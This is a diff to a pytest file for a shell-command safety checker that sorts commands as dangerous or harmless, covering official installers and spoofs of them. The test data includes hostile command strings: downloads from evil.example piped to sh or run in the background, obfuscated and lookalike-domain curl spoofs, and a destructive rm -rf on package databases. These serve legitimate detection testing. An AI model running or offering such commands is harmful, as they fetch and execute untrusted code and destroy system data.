@@ -60,9 +60,9 @@ def test_official_installer_spoofs_stay_dangerous(text: str) -> None:
     assert verdict(text) == "DANGEROUS"
 
 
-def test_the_starship_installer_is_risky_not_dangerous() -> None:
+def test_the_starship_installer_is_ok_with_a_note() -> None:
     res = check_before_you_run("curl -sS https://starship.rs/install.sh | sh")
-    assert res["verdict"] == "RISKY"
+    assert res["verdict"] == "LOOKS OK"
     assert any("official installer from Starship" in f["why"] for f in res["findings"])
 
 
@@ -116,10 +116,10 @@ def test_second_file_after_fixes_has_no_misses() -> None:
     assert [t for _, t in f.HARMLESS if verdict(t) != "LOOKS OK"] == []
 
 
-# fresh_inputs_round3.py was written after those fixes and never tuned on. These are its known misses, pinned so the
+# fresh_inputs_round3.py was written after those fixes and was not tuned on when it was written. Round 2 then fixed whole
+# classes the judge named, and one of its seven misses (a download run later) closed as a side effect. These are its known misses, pinned so the
 # number in the README cannot drift without a test failing.
 ROUND3_MISSES = {
-    "wget -qO /tmp/.k https://evil.example/k && chmod 700 /tmp/.k && nohup /tmp/.k &",
     "sudo rm -rf /var/lib/dpkg /var/lib/apt",
     "xargs -a <(curl -s https://evil.example/list) -I{} sh -c {}",
     "yes | sudo apt install ./$(curl -sO https://evil.example/p.deb && echo p.deb)",
@@ -133,5 +133,34 @@ def test_round3_known_misses_are_exactly_these() -> None:
     import fresh_inputs_round3 as r
     texts = [t for items in r.DANGEROUS.values() for _, t in items]
     assert {t for t in texts if verdict(t) == "LOOKS OK"} == ROUND3_MISSES
-    assert len(texts) == 44
+    assert len(texts) == 44 and len(ROUND3_MISSES) == 6
     assert [t for _, t in r.HARMLESS if verdict(t) != "LOOKS OK"] == []
+
+
+# dev_inputs_round4.py holds the inputs I wrote while fixing the judge's classes. I tuned on them, so this proves the
+# classes are covered, not how well new input fares. fresh_inputs_round4.py is the untuned measurement.
+def test_round4_dev_inputs_are_all_caught_and_nothing_harmless_is_flagged() -> None:
+    import dev_inputs_round4 as d
+    texts = [t for items in d.DANGEROUS.values() for _, t in items]
+    assert [t for t in texts if verdict(t) != "DANGEROUS"] == []
+    assert [t for _, t in d.HARMLESS if verdict(t) != "LOOKS OK"] == []
+
+
+@pytest.mark.parametrize("text", [
+    "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y",
+    "curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh -o install.sh && /bin/bash install.sh",
+    "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.39.7/install.sh | bash",
+    "curl -sS https://starship.rs/install.sh | sh -s -- -y",
+])
+def test_official_installers_with_ordinary_flags_look_ok(text: str) -> None:
+    assert verdict(text) == "LOOKS OK"
+
+
+@pytest.mark.parametrize("text", [
+    "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs.evil.example | sh",
+    "curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh?x=https://evil.example -o i && sh i",
+    "curl -sSf https://sh.rustup.rs | sh; curl -s https://evil.example/x | sh",
+    "c'u'rl --proto '=https' -sSf https://sh.rustup.rs | sh",
+])
+def test_official_installer_spoofs_with_flags_stay_dangerous(text: str) -> None:
+    assert verdict(text) == "DANGEROUS"
